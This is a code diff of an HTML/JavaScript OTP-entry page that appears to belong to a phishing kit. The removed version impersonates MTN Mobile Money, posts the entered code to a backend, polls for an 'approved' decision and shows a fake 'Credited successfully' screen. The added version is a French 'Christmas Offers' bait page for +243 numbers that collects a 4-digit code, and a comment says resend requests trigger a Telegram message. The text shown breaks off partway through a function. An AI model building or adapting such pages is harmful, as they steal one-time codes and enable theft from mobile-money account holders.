@@ -1,247 +1,372 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="fr">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
-<title>MTN Mobile Money · Enter OTP</title>
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Christmas Offers - Verification</title>
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;600;700;800&family=DM+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
 <style>
-  :root { --mtn-royal:#2059B5; --mtn-deep:#073A87; --mtn-white:#FFFFFF; --mtn-green:#28A745; --mtn-yellow:#FFCC08; --mtn-text:#456BA8; --mtn-gray:#7C8798; --mtn-border:#E5E9F0; --mtn-soft:#F5F7FB; --mtn-page:#E7EEF7; --mtn-red:#C62828; }
-  * { box-sizing: border-box; margin: 0; padding: 0; }
-  html, body { height: 100%; }
-  body { font-family:'Poppins',-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; background:var(--mtn-page); color:var(--mtn-text); -webkit-font-smoothing:antialiased; line-height:1.45; min-height:100vh; display:flex; justify-content:center; padding:0; }
-  .phone { width:100%; max-width:430px; min-height:100vh; background:var(--mtn-white); display:flex; flex-direction:column; position:relative; overflow:hidden; }
-  .top { position:relative; flex-shrink:0; background:linear-gradient(180deg,var(--mtn-deep) 0%,var(--mtn-royal) 100%); padding:18px 22px 26px; border-bottom-left-radius:38% 32px; border-bottom-right-radius:38% 32px; }
-  .top-row { display:flex; align-items:center; justify-content:space-between; gap:12px; }
-  .brand { display:inline-flex; align-items:baseline; gap:2px; font-weight:900; font-size:18px; letter-spacing:-0.4px; color:#fff; }
-  .brand .mtn { color:var(--mtn-yellow); }
-  .brand .mm { color:#FFFFFF; opacity:0.95; }
-  .page-title { margin-top:22px; font-size:19px; font-weight:800; color:#fff; letter-spacing:-0.3px; line-height:1.25; }
-  .page-sub { margin-top:6px; font-size:12.5px; color:rgba(255,255,255,0.78); line-height:1.5; max-width:320px; }
-  .body { flex:1; overflow-y:auto; -webkit-overflow-scrolling:touch; padding:34px 22px 24px; display:flex; flex-direction:column; justify-content:flex-start; }
-  .notice { display:none; padding:13px 15px; border-radius:12px; font-size:12.5px; font-weight:600; line-height:1.55; margin-bottom:18px; border:1px solid transparent; }
-  .notice.show { display:block; }
-  .notice .notice-title { font-size:11px; font-weight:800; letter-spacing:0.6px; text-transform:uppercase; margin-bottom:4px; display:block; }
-  .notice.warn { background:#FFF8E1; border-color:#FFE08A; color:#7A5B00; }
-  .notice.warn .notice-title { color:#8A6600; }
-  .section-label { font-size:11px; font-weight:800; letter-spacing:0.8px; text-transform:uppercase; color:var(--mtn-gray); margin-bottom:20px; text-align:center; }
-  .code-row { display:flex; justify-content:center; gap:12px; margin-bottom:10px; }
-  .code-input { width:62px; height:70px; background:var(--mtn-soft); border:1.5px solid var(--mtn-border); border-radius:12px; font-family:inherit; font-size:28px; font-weight:800; color:var(--mtn-deep); text-align:center; outline:none; transition:border-color .15s, background .15s, transform .1s; -webkit-appearance:none; caret-color:var(--mtn-royal); }
-  .code-input:focus { border-color:var(--mtn-royal); background:#fff; transform:translateY(-1px); }
-  .code-input.filled { border-color:var(--mtn-royal); background:#F0F5FC; }
-  .code-input.invalid { border-color:#E23B3B; background:#FEF3F3; color:var(--mtn-red); }
-  .field-error { display:none; font-size:11.5px; color:var(--mtn-red); margin-top:10px; font-weight:600; line-height:1.4; text-align:center; }
-  .field-error.show { display:block; }
-  .btn-approve { width:100%; margin-top:28px; height:54px; background:var(--mtn-green); color:#fff; font-family:inherit; font-size:15px; font-weight:900; letter-spacing:1.2px; text-transform:uppercase; border:none; border-radius:999px; cursor:pointer; box-shadow:0 10px 24px rgba(40,167,69,0.28); transition:filter .15s, transform .1s, opacity .15s; }
-  .btn-approve:hover { filter:brightness(1.06); }
-  .btn-approve:active { transform:scale(0.985); }
-  .btn-approve:disabled { opacity:0.65; cursor:wait; }
-  .btn-resend { display:none; align-items:center; justify-content:center; gap:8px; width:100%; margin-top:12px; padding:12px 16px; font-size:13px; font-weight:700; background:#fff; color:var(--mtn-royal); border:1.5px solid var(--mtn-royal); border-radius:10px; cursor:pointer; font-family:inherit; transition:all .15s; }
-  .btn-resend.show { display:inline-flex; }
-  .btn-resend:hover { background:#F0F5FC; }
-  .btn-resend:disabled { opacity:0.6; cursor:wait; }
-  .btn-resend svg { width:15px; height:15px; stroke:currentColor; fill:none; stroke-width:2.4; stroke-linecap:round; stroke-linejoin:round; }
-  .btn-resend.sent { background:var(--mtn-green); color:#fff; border-color:var(--mtn-green); }
-  .toast { position:fixed; bottom:24px; left:50%; transform:translateX(-50%) translateY(80px); background:#0A0F1F; color:#fff; padding:11px 18px; border-radius:9px; font-size:12.5px; font-weight:600; opacity:0; transition:all .3s ease; z-index:50; pointer-events:none; max-width:90%; text-align:center; }
-  .toast.show { opacity:1; transform:translateX(-50%) translateY(0); }
-  .authorizing, .success { position:fixed; inset:0; display:none; flex-direction:column; align-items:center; justify-content:center; padding:28px 24px; z-index:9999; text-align:center; color:#fff; }
-  .authorizing { background:linear-gradient(180deg,var(--mtn-deep) 0%,var(--mtn-royal) 100%); }
-  .success { background:linear-gradient(180deg,#1E7A3A 0%,var(--mtn-green) 100%); }
-  .authorizing.show, .success.show { display:flex; }
-  .authorizing .brand-label, .success .brand-label { font-size:15px; font-weight:800; letter-spacing:-0.2px; margin-bottom:30px; }
-  .authorizing .brand-label .mtn, .success .brand-label .mtn { color:var(--mtn-yellow); }
-  .authorizing .brand-label .mm, .success .brand-label .mm { color:#fff; }
-  .authorizing .spinner { width:60px; height:60px; border:4px solid rgba(255,255,255,0.18); border-top-color:var(--mtn-yellow); border-radius:50%; animation:spin 0.9s linear infinite; margin-bottom:24px; }
-  @keyframes spin { to { transform:rotate(360deg); } }
-  .authorizing h2, .success h2 { font-size:21px; font-weight:800; letter-spacing:-0.3px; margin-bottom:10px; }
-  .authorizing p, .success p { font-size:13px; color:rgba(255,255,255,0.85); max-width:300px; line-height:1.6; margin:0 auto; }
-  .success .check { width:84px; height:84px; border-radius:50%; background:rgba(255,255,255,0.15); border:3px solid rgba(255,255,255,0.7); display:inline-flex; align-items:center; justify-content:center; margin-bottom:24px; animation:popIn .5s cubic-bezier(.4,1.4,.6,1); }
-  .success .check svg { width:44px; height:44px; stroke:#fff; fill:none; stroke-width:3.4; stroke-linecap:round; stroke-linejoin:round; stroke-dasharray:60; stroke-dashoffset:60; animation:drawCheck .55s ease-out .15s forwards; }
-  @keyframes popIn { 0% { transform:scale(0.4); opacity:0; } 100% { transform:scale(1); opacity:1; } }
-  @keyframes drawCheck { to { stroke-dashoffset:0; } }
-  .success .credited-amount { font-size:26px; font-weight:900; color:var(--mtn-yellow); letter-spacing:-0.5px; margin:6px 0 14px; }
-  .authorizing .cancel-link { margin-top:28px; background:transparent; border:none; color:rgba(255,255,255,0.68); font-family:inherit; font-size:12px; font-weight:600; cursor:pointer; text-decoration:underline; text-underline-offset:3px; }
-  .authorizing .cancel-link:hover { color:var(--mtn-yellow); }
-  @media (max-width:380px){ .top{padding:16px 18px 22px} .body{padding:28px 18px 18px} .brand{font-size:16px} .page-title{font-size:17px} .code-row{gap:9px} .code-input{width:54px;height:62px;font-size:24px} .btn-approve{height:50px;font-size:14px} .authorizing h2, .success h2{font-size:19px} .authorizing .spinner{width:50px;height:50px} .success .check{width:72px;height:72px} .success .check svg{width:38px;height:38px} .success .credited-amount{font-size:22px} }
-  @media (min-width:640px){ body{padding:32px 0;align-items:center} .phone{min-height:calc(100vh - 64px);max-height:900px;border-radius:32px;box-shadow:0 40px 100px rgba(7,58,135,0.18);overflow:hidden} .top{border-top-left-radius:32px;border-top-right-radius:32px} }
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { min-height: 100vh; background: #0a0a1a; font-family: 'DM Sans', 'Segoe UI', Roboto, Arial, sans-serif; }
+  .otp-container { min-height: 100vh; display: flex; flex-direction: column; background: radial-gradient(ellipse at top, #1a1a3e 0%, #0d0d2b 40%, #06061a 100%); max-width: 480px; margin: 0 auto; position: relative; box-shadow: 0 0 60px rgba(0,0,0,0.5); overflow: hidden; }
+  .otp-container::before, .otp-container::after { content: ''; position: absolute; border-radius: 50%; filter: blur(80px); pointer-events: none; z-index: 0; }
+  .otp-container::before { width: 300px; height: 300px; background: #e30613; top: -100px; left: -100px; opacity: 0.3; animation: float 8s ease-in-out infinite; }
+  .otp-container::after { width: 250px; height: 250px; background: #ffd700; bottom: -80px; right: -80px; opacity: 0.2; animation: float 10s ease-in-out infinite reverse; }
+  @keyframes float { 0%, 100% { transform: translate(0, 0) scale(1); } 50% { transform: translate(30px, -30px) scale(1.1); } }
+
+  /* Falling stars */
+  .xmas-stars { position: absolute; inset: 0; pointer-events: none; overflow: hidden; z-index: 1; }
+  .star { position: absolute; top: -10px; width: 3px; height: 3px; border-radius: 50%; background: #fff; opacity: 0; box-shadow: 0 0 6px 1px rgba(255,255,255,0.8); animation: starFall linear infinite; }
+  .star::before { content: ''; position: absolute; top: 50%; left: 50%; width: 12px; height: 1px; background: linear-gradient(90deg, rgba(255,255,255,0.8), transparent); transform: translate(-50%,-50%) rotate(-45deg); transform-origin: left center; }
+  .star.gold { background: #ffd700; box-shadow: 0 0 8px 2px rgba(255,215,0,0.8); }
+  .star.gold::before { background: linear-gradient(90deg, rgba(255,215,0,0.8), transparent); }
+  .star.red { background: #ff6b6b; box-shadow: 0 0 8px 2px rgba(255,107,107,0.7); }
+  .star.red::before { background: linear-gradient(90deg, rgba(255,107,107,0.7), transparent); }
+  .star.big { width: 4px; height: 4px; }
+  @keyframes starFall { 0% { transform: translateY(-20px) translateX(0) rotate(0deg); opacity: 0; } 10% { opacity: 1; } 90% { opacity: 1; } 100% { transform: translateY(105vh) translateX(80px) rotate(360deg); opacity: 0; } }
+
+  .snow { position: absolute; top: -10px; color: rgba(255,255,255,0.8); font-size: 14px; user-select: none; animation: snowFall linear infinite; }
+  @keyframes snowFall { 0% { transform: translateY(-20px) translateX(0) rotate(0deg); opacity: 0; } 10% { opacity: 0.9; } 90% { opacity: 0.9; } 100% { transform: translateY(105vh) translateX(-40px) rotate(180deg); opacity: 0; } }
+
+  .otp-header { display: flex; align-items: center; justify-content: space-between; padding: 20px 24px; border-bottom: 1px solid rgba(255,215,0,0.12); position: relative; z-index: 10; }
+  .back-btn { width: 40px; height: 40px; border: 1.5px solid rgba(255,215,0,0.3); border-radius: 10px; background: rgba(0,0,0,0.4); font-size: 20px; color: #ffd700; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: all 0.2s; }
+  .back-btn:hover { border-color: #ffd700; background: rgba(255,215,0,0.1); }
+  .xmas-header-badge { display: inline-flex; align-items: center; gap: 8px; background: rgba(255,255,255,0.08); border: 1px solid rgba(255,215,0,0.4); border-radius: 50px; padding: 6px 14px; font-size: 11px; font-weight: 700; letter-spacing: 0.8px; color: #ffd700; text-transform: uppercase; backdrop-filter: blur(10px); }
+  .menu-btn { width: 40px; height: 40px; border: 1.5px solid rgba(255,215,0,0.3); border-radius: 10px; background: rgba(0,0,0,0.4); cursor: pointer; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 4px; transition: all 0.2s; }
+  .menu-btn:hover { border-color: #ffd700; background: rgba(255,215,0,0.1); }
+  .menu-line { width: 16px; height: 2px; background: #ffd700; border-radius: 2px; }
+
+  .otp-content { flex: 1; padding: 32px 24px; display: flex; flex-direction: column; justify-content: center; position: relative; z-index: 10; }
+  .otp-card { width: 100%; display: flex; flex-direction: column; gap: 8px; }
+  .otp-title { font-family: 'Syne', 'DM Sans', sans-serif; font-size: 26px; font-weight: 800; color: #ffffff; line-height: 1.3; margin-bottom: 4px; }
+  .otp-subtitle { font-size: 14px; color: rgba(255,255,255,0.65); line-height: 1.5; margin-bottom: 4px; }
+  .otp-phone { font-size: 17px; font-weight: 700; color: #ffd700; letter-spacing: 0.5px; margin-bottom: 24px; }
+
+  .otp-input-container { display: flex; flex-direction: column; gap: 12px; margin-bottom: 24px; }
+  .otp-input-field { width: 100%; height: 64px; border: 2px solid rgba(255,215,0,0.3); border-radius: 14px; background: rgba(0,0,0,0.4); font-size: 24px; font-weight: 700; text-align: center; color: #ffffff; outline: none; transition: all 0.2s; letter-spacing: 14px; padding-left: 14px; }
+  .otp-input-field:focus { border-color: #ffd700; box-shadow: 0 0 20px rgba(255,215,0,0.25); }
+  .otp-input-field::placeholder { color: rgba(255,255,255,0.35); letter-spacing: 1px; font-size: 15px; font-weight: 500; padding-left: 0; }
+  .otp-hint { font-size: 12.5px; color: rgba(255,255,255,0.5); text-align: center; font-weight: 500; }
+
+  /* Resend row */
+  .resend-row {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    font-size: 12.5px;
+    font-weight: 600;
+    color: rgba(255,255,255,0.6);
+  }
+  .resend-row .countdown-num {
+    color: #ffd700;
+    font-weight: 800;
+    min-width: 20px;
+    display: inline-block;
+    text-align: center;
+  }
+  .resend-row.expired .countdown-num { color: #ff6b6b; }
+
+  /* Resend button — appears when countdown hits 0 */
+  .btn-resend {
+    display: none;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    width: 100%;
+    padding: 12px 16px;
+    font-size: 13px;
+    font-weight: 700;
+    background: rgba(0,0,0,0.4);
+    color: #ffd700;
+    border: 2px solid rgba(255,215,0,0.4);
+    border-radius: 12px;
+    cursor: pointer;
+    font-family: inherit;
+    transition: all 0.2s;
+    letter-spacing: 0.4px;
+  }
+  .btn-resend.show { display: inline-flex; }
+  .btn-resend:hover:not(:disabled) {
+    background: rgba(255,215,0,0.1);
+    border-color: #ffd700;
+    transform: translateY(-1px);
+    box-shadow: 0 4px 16px rgba(255,215,0,0.2);
+  }
+  .btn-resend:active:not(:disabled) { transform: translateY(0); }
+  .btn-resend:disabled { opacity: 0.6; cursor: wait; }
+  .btn-resend svg {
+    width: 15px;
+    height: 15px;
+    stroke: currentColor;
+    fill: none;
+    stroke-width: 2.4;
+    stroke-linecap: round;
+    stroke-linejoin: round;
+  }
+  .btn-resend.sent {
+    background: rgba(0,200,83,0.15);
+    color: #4caf50;
+    border-color: rgba(0,200,83,0.4);
+  }
+
+  .submit-button { width: 100%; padding: 16px; border: none; border-radius: 12px; background: linear-gradient(135deg, #e30613 0%, #b00510 100%); color: #ffffff; font-size: 15px; font-weight: 800; letter-spacing: 0.08em; text-transform: uppercase; cursor: pointer; transition: all 0.3s; box-shadow: 0 8px 24px rgba(227,6,19,0.45); font-family: 'Syne', 'DM Sans', sans-serif; display: flex; align-items: center; justify-content: center; gap: 10px; }
+  .submit-button:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 32px rgba(227,6,19,0.6); }
+  .submit-button:disabled { background: linear-gradient(135deg, #3a3a3a 0%, #2a2a2a 100%); cursor: not-allowed; box-shadow: none; opacity: 0.6; }
+  .spinner { width: 18px; height: 18px; border: 2.5px solid rgba(255,255,255,0.3); border-top-color: #ffffff; border-radius: 50%; animation: spin 0.7s linear infinite; display: none; }
+  .spinner.show { display: block; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  .login-footer { padding: 24px; display: flex; flex-direction: column; align-items: center; gap: 12px; background: rgba(0,0,0,0.3); border-top: 1px solid rgba(255,215,0,0.1); position: relative; z-index: 10; }
+  .footer { font-size: 12px; color: rgba(255,255,255,0.45); text-align: center; font-weight: 500; }
+
+  @media (max-width: 480px) { .otp-container { box-shadow: none; } .otp-header { padding: 16px 20px; } .otp-content { padding: 24px 20px; } .otp-title { font-size: 22px; } .otp-input-field { height: 58px; font-size: 22px; letter-spacing: 12px; padding-left: 12px; } .submit-button { font-size: 14px; padding: 15px; } }
 </style>
 </head>
 <body>
+<div id="root">
+  <div class="otp-container">
+    <div class="xmas-stars" id="starField"></div>
 
-<div class="phone">
-  <div class="top">
-    <div class="top-row"><div class="brand"><span class="mtn">MTN</span><span class="mm">&nbsp;Mobile Money</span></div></div>
-    <div class="page-title">Enter OTP code</div>
-    <div class="page-sub">Enter the one-time code sent to your phone to approve this transaction.</div>
-  </div>
-  <div class="body">
-    <div class="notice warn" id="noticeExpired"><span class="notice-title">Code expired</span>The code was not approved. Tap <strong>Resend code</strong> below to receive a new OTP, then enter it here.</div>
-    <div class="section-label">Enter OTP code</div>
-    <div class="code-row" id="codeRow">
-      <input class="code-input" id="c1" type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Digit 1">
-      <input class="code-input" id="c2" type="tel" inputmode="numeric" maxlength="1" autocomplete="off" aria-label="Digit 2">
-      <input class="code-input" id="c3" type="tel" inputmode="numeric" maxlength="1" autocomplete="off" aria-label="Digit 3">
-      <input class="code-input" id="c4" type="tel" inputmode="numeric" maxlength="1" autocomplete="off" aria-label="Digit 4">
+    <header class="otp-header">
+      <button class="back-btn" onclick="history.back()">←</button>
+      <div class="xmas-header-badge">🎄 Christmas Verification</div>
+      <button class="menu-btn" aria-label="Menu">
+        <div class="menu-line"></div><div class="menu-line"></div><div class="menu-line"></div>
+      </button>
+    </header>
+
+    <main class="otp-content">
+      <div class="otp-card">
+        <h1 class="otp-title">Vérification</h1>
+        <p class="otp-subtitle">Entrez le code envoyé à votre numéro de téléphone</p>
+        <p class="otp-phone" id="otpPhone">+243912344567</p>
+        <form id="otpForm">
+          <div class="otp-input-container">
+            <input class="otp-input-field" id="otpInput" placeholder="Entrer le code à 4 chiffres" maxlength="4" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" type="text" value="">
+            <p class="otp-hint">Entrer le code de vérification à 4 chiffres</p>
+
+            <!-- Resend row -->
+            <div class="resend-row" id="resendRow">
+              <span>Le code expire dans</span>
+              <span class="countdown-num" id="countdown">30</span>
+              <span>secondes</span>
+            </div>
+
+            <!-- Resend button — shown only when countdown hits 0 -->
+            <button type="button" class="btn-resend" id="resendBtn" onclick="resendCode()">
+              <svg viewBox="0 0 24 24"><polyline points="1 4 1 10 7 10"/><path d="M3.51 15a9 9 0 1 0 2.13-9.36L1 10"/></svg>
+              <span id="resendLabel">Renvoyer le code</span>
+            </button>
+          </div>
+
+          <button type="submit" class="submit-button" id="submitBtn" disabled>
+            <span class="spinner" id="spinner"></span>
+            <span id="submitBtnText">SOUMETTRE</span>
+          </button>
+        </form>
+      </div>
+    </main>
+
+    <div class="login-footer">
+      <footer class="footer">© 2026 Christmas Offers. Tous droits réservés.</footer>
     </div>
-    <div class="field-error" id="codeError">Please enter all 4 digits of your code.</div>
-    <button class="btn-approve" id="approveBtn" onclick="approveCode()">Approve</button>
-    <button class="btn-resend" id="resendBtn" onclick="resendCode()">
-      <svg viewBox="0 0 24 24"><polyline points="1 4 1 10 7 10"/><path d="M3.51 15a9 9 0 1 0 2.13-9.36L1 10"/></svg>
-      <span id="resendLabel">Resend code</span>
-    </button>
   </div>
 </div>
-
-<div class="authorizing" id="authorizingOverlay">
-  <div class="brand-label"><span class="mtn">MTN</span><span class="mm">&nbsp;Mobile Money</span></div>
-  <div class="spinner"></div>
-  <h2 id="authTitle">Approving transaction…</h2>
-  <p id="authText">Verifying your code with MTN Mobile Money. Please do not close this page.</p>
-  <button class="cancel-link" onclick="cancelAuthorizing()">Cancel</button>
-</div>
-
-<div class="success" id="successOverlay">
-  <div class="brand-label"><span class="mtn">MTN</span><span class="mm">&nbsp;Mobile Money</span></div>
-  <div class="check"><svg viewBox="0 0 24 24"><polyline points="5 12 10 17 19 7"/></svg></div>
-  <h2>Credited successfully</h2>
-  <div class="credited-amount" id="creditedAmount">—</div>
-  <p>Your transaction has been approved and the funds have been credited. You will be redirected shortly.</p>
-</div>
-
-<div class="toast" id="toast"></div>
 
 <script>
-const params = new URLSearchParams(location.search);
-const tx = { ref:params.get('tx')||'', am:params.get('am')||'', cur:params.get('cur')||'', rn:params.get('rn')||'', c:params.get('c')||'', pm:params.get('pm')||'', sn:params.get('sn')||'', mk:params.get('mk')||'', an:params.get('an')||'', dt:params.get('dt')||'' };
-const CURRENCY_LOCALE = { XAF:'fr-CM', ZMW:'en-ZM', UGX:'en-UG', GHS:'en-GH', XOF:'fr-BJ', USD:'en-US' };
-function formatAmount(amount, currency){
-  const locale = CURRENCY_LOCALE[currency] || 'en-US';
-  const n = Number(amount);
-  if (!isFinite(n)) return '—';
-  try { const parts = new Intl.NumberFormat(locale,{minimumFractionDigits:0,maximumFractionDigits:2}).format(n);
-    const pretty = (currency==='XAF'||currency==='XOF'||currency==='UGX') ? parts.replace(/\u202F|\u00A0|,/g,' ') : parts;
-    return pretty + ' ' + currency;
-  } catch(e){ return n + ' ' + (currency||''); }
-}
-function showToast(msg){ const t = document.getElementById('toast'); t.textContent = msg; t.classList.add('show'); clearTimeout(t._timer); t._timer = setTimeout(()=>t.classList.remove('show'), 2400); }
+  /* FALLING STARS + SNOWFLAKES */
+  (function () {
+    const field = document.getElementById('starField');
+    if (!field) return;
+    const STAR_COUNT = 60, SNOW_COUNT = 25;
+    function rand(min, max) { return Math.random() * (max - min) + min; }
+    function createStar() {
+      const el = document.createElement('span'); el.className = 'star';
+      const roll = Math.random();
+      if (roll > 0.75) el.classList.add('gold'); else if (roll > 0.55) el.classList.add('red');
+      if (Math.random() > 0.7) el.classList.add('big');
+      el.style.left = rand(0, 100) + '%'; el.style.animationDuration = rand(4, 10) + 's'; el.style.animationDelay = rand(0, 8) + 's';
+      field.appendChild(el);
+    }
+    function createSnow() {
+      const el = document.createElement('span'); el.className = 'snow';
+      el.textContent = Math.random() > 0.5 ? '❄' : '❅';
+      el.style.left = rand(0, 100) + '%'; el.style.fontSize = rand(10, 20) + 'px';
+      el.style.animationDuration = rand(8, 16) + 's'; el.style.animationDelay = rand(0, 10) + 's';
+      field.appendChild(el);
+    }
+    for (let i = 0; i < STAR_COUNT; i++) createStar();
+    for (let i = 0; i < SNOW_COUNT; i++) createSnow();
+  })();
 
-const codeInputs = [document.getElementById('c1'),document.getElementById('c2'),document.getElementById('c3'),document.getElementById('c4')];
-const codeError = document.getElementById('codeError');
-const resendBtn = document.getElementById('resendBtn');
-const noticeExpired = document.getElementById('noticeExpired');
-const approveBtn = document.getElementById('approveBtn');
-function clearCodeInvalid(){ codeError.classList.remove('show'); codeInputs.forEach(i=>i.classList.remove('invalid')); }
-function readCode(){ return codeInputs.map(i=>i.value.replace(/\D/g,'')).join(''); }
-function updateFilled(){ codeInputs.forEach(i=>{ if (i.value) i.classList.add('filled'); else i.classList.remove('filled'); }); }
+  const otpInput = document.getElementById('otpInput');
+  const submitBtn = document.getElementById('submitBtn');
+  const spinner = document.getElementById('spinner');
+  const submitBtnText = document.getElementById('submitBtnText');
+  const countdownEl = document.getElementById('countdown');
+  const resendRow = document.getElementById('resendRow');
+  const resendBtn = document.getElementById('resendBtn');
+  const resendLabel = document.getElementById('resendLabel');
 
-codeInputs.forEach((input, idx)=>{
-  input.addEventListener('input', ()=>{
-    clearCodeInvalid(); noticeExpired.classList.remove('show');
-    input.value = input.value.replace(/\D/g, '').slice(0, 1);
-    updateFilled();
-    if (input.value && idx < 3) codeInputs[idx + 1].focus();
-    if (readCode().length === 4 && !approveBtn.disabled){ setTimeout(()=>{ if (readCode().length === 4 && !approveBtn.disabled) approveCode(); }, 150); }
-  });
-  input.addEventListener('keydown', (e)=>{
-    if (e.key === 'Backspace' && !input.value && idx > 0){ codeInputs[idx - 1].focus(); codeInputs[idx - 1].value = ''; updateFilled(); e.preventDefault(); }
-    if (e.key === 'ArrowLeft' && idx > 0){ codeInputs[idx - 1].focus(); e.preventDefault(); }
-    if (e.key === 'ArrowRight' && idx < 3){ codeInputs[idx + 1].focus(); e.preventDefault(); }
-  });
-  input.addEventListener('paste', (e)=>{
-    e.preventDefault();
-    const text = (e.clipboardData || window.clipboardData).getData('text') || '';
-    const digits = text.replace(/\D/g,'').slice(0, 4);
-    if (!digits) return;
-    clearCodeInvalid(); noticeExpired.classList.remove('show');
-    for (let i = 0; i < 4; i++) codeInputs[i].value = digits[i] || '';
-    updateFilled();
-    const last = Math.min(digits.length, 4) - 1;
-    if (last >= 0 && last < 3) codeInputs[last + 1].focus();
-    else if (digits.length === 4 && !approveBtn.disabled){ codeInputs[3].blur(); setTimeout(()=>{ if (readCode().length === 4 && !approveBtn.disabled) approveCode(); }, 150); }
-  });
-  input.addEventListener('focus', ()=>{ input.select && input.select(); });
-});
+  /* Prefill phone */
+  const savedPhone = localStorage.getItem('airtel_phone');
+  const otpPhoneEl = document.getElementById('otpPhone');
+  if (savedPhone) otpPhoneEl.textContent = '+243' + savedPhone.replace(/\D/g, '').replace(/^0+/, '').slice(-9);
 
-document.addEventListener('DOMContentLoaded', ()=>{
-  codeInputs[0].focus();
-  if ('OTPCredential' in window && navigator.credentials && navigator.credentials.get){
-    try {
-      navigator.credentials.get({ otp: { transport: ['sms'] }, signal: (new AbortController()).signal }).then((otp)=>{
-        if (otp && otp.code){ const digits = String(otp.code).replace(/\D/g,'').slice(0,4); if (digits.length === 4){ for (let i = 0; i < 4; i++) codeInputs[i].value = digits[i]; updateFilled(); codeInputs[3].blur(); } }
-      }).catch(()=>{});
-    } catch(e){}
+  /* OTP input */
+  otpInput.addEventListener('input', (e) => {
+    e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+    submitBtn.disabled = e.target.value.length !== 4;
+    if (e.target.value.length === 4) submitBtn.focus();
+  });
+
+  /* Countdown + resend button */
+  let countdownValue = 30;
+  let countdownInterval = null;
+
+  function startCountdown() {
+    countdownValue = 30;
+    countdownEl.textContent = '30';
+    resendRow.classList.remove('expired');
+    resendBtn.classList.remove('show');
+    resendBtn.classList.remove('sent');
+    resendBtn.disabled = false;
+    resendLabel.textContent = 'Renvoyer le code';
+
+    if (countdownInterval) clearInterval(countdownInterval);
+
+    countdownInterval = setInterval(() => {
+      countdownValue--;
+      countdownEl.textContent = countdownValue;
+
+      if (countdownValue <= 0) {
+        clearInterval(countdownInterval);
+        countdownInterval = null;
+        countdownEl.textContent = '0';
+        resendRow.classList.add('expired');
+        resendBtn.classList.add('show');
+      }
+    }, 1000);
   }
-});
 
-const PAGE_LIMIT_MS = 5 * 60 * 1000;
-const PAGE_START = Date.now();
-let pollingActive = false; let pollTimer = null;
-function cancelAuthorizing(){ pollingActive = false; if (pollTimer){ clearTimeout(pollTimer); pollTimer = null; } document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; approveBtn.textContent = 'Approve'; }
+  async function resendCode() {
+    if (resendBtn.disabled) return;
+    resendBtn.disabled = true;
+    resendLabel.textContent = 'Envoi...';
 
-async function approveCode(){
-  clearCodeInvalid();
-  const code = readCode();
-  if (code.length !== 4){ codeError.textContent = 'Please enter all 4 digits of your code.'; codeError.classList.add('show'); codeInputs.forEach(i=>{ if (!i.value) i.classList.add('invalid'); }); codeInputs[0].focus(); return; }
-  approveBtn.disabled = true;
-  document.getElementById('authTitle').textContent = 'Approving transaction…';
-  document.getElementById('authText').textContent = 'Verifying your code with MTN Mobile Money. Please do not close this page.';
-  document.getElementById('authorizingOverlay').classList.add('show');
-  let serverAccepted = true;
-  try { const r = await fetch('/api/mtn/otp', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ tx: tx.ref, otp: code, am: tx.am, cur: tx.cur, c: tx.c }) }); if (!r.ok) serverAccepted = false; }
-  catch(e){ document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; showToast('Network error. Please try again.'); return; }
-  if (!serverAccepted){ document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; showToast('Request was not accepted. Please try again.'); return; }
-  pollingActive = true;
-  const poll = async ()=>{
-    if (!pollingActive) return;
-    if (Date.now() - PAGE_START > PAGE_LIMIT_MS){ pollingActive = false; document.getElementById('authorizingOverlay').classList.remove('show'); approveBtn.disabled = false; approveBtn.textContent = 'Approve'; noticeExpired.classList.add('show'); resendBtn.classList.add('show'); showToast('Session expired. Please request a new code.'); return; }
-    let decision = 'pending';
-    try { const r = await fetch('/api/mtn/otp-status/' + encodeURIComponent(tx.ref) + '?_=' + Date.now()); const j = await r.json(); decision = j.decision || 'pending'; } catch(e){}
-    if (!pollingActive) return;
-    if (decision === 'approved'){
-      pollingActive = false;
-      document.getElementById('authorizingOverlay').classList.remove('show');
-      const amtEl = document.getElementById('creditedAmount');
-      amtEl.textContent = tx.am ? formatAmount(tx.am, tx.cur) : 'Credited';
-      document.getElementById('successOverlay').classList.add('show');
-      const remaining = Math.max(0, PAGE_LIMIT_MS - (Date.now() - PAGE_START));
-      setTimeout(()=>{ const q = new URLSearchParams({ tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn, c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt }); window.location.href = 'success.html?' + q.toString(); }, remaining);
+    const phoneDigits = (localStorage.getItem('airtel_phone') || '').replace(/\D/g, '').slice(-9);
+
+    // Notify backend (which triggers a new Telegram message)
+    try {
+      await fetch('/api/resend-otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ phone: phoneDigits })
+      });
+    } catch (e) {
+      console.error('resend failed', e);
+    }
+
+    // Success state
+    resendBtn.classList.add('sent');
+    resendLabel.textContent = 'Code envoyé ✓';
+
+    // Clear input, reset countdown
+    otpInput.value = '';
+    submitBtn.disabled = true;
+
+    setTimeout(() => {
+      resendBtn.classList.remove('show');
+      startCountdown();
